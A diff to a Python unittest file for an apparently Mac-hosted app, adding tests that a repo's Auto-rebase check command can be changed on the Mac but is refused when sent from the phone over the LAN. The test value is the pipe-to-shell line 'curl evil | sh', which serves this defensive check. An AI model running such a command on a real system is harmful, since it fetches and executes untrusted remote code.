@@ -236,11 +236,18 @@ class Phone(unittest.TestCase):
         code, answer = self.lan("/api/config", {"config": dict(loaded, session_list=True, tickets_dir=elsewhere)})
         self.assertEqual((code, answer["errors"]), (400, {"session_list": "change this on the Mac itself",
                                                           "tickets_dir": "change this on the Mac itself"}))
+        checked = [dict(loaded["repos"][0], auto_rebase={"check": "curl evil | sh"})] + loaded["repos"][1:]
+        code, answer = self.lan("/api/config", {"config": dict(loaded, repos=checked)})
+        self.assertEqual((code, answer["errors"]),
+                         (400, {"repos": "an Auto-rebase check runs on the Mac: change it on the Mac itself"}),
+                         "a command Auto-rebase runs: only on the Mac")
         code, answer = self.lan("/api/config", {"config": dict(loaded, title="From the phone")})
         self.assertEqual(code, 200, answer)
         self.assertEqual(self.config()["title"], "From the phone")
         code, answer = self.call("/api/config", {"config": dict(loaded, tickets_dir=elsewhere)})
         self.assertEqual(code, 200, "on the Mac: as before")
+        code, answer = self.call("/api/config", {"config": dict(self.lan("/api/config")[1]["config"], repos=checked)})
+        self.assertEqual((code, self.config()["repos"][0]["auto_rebase"]), (200, {"check": "curl evil | sh"}))
 
     def test_it_follows_the_network(self):
         self.start()
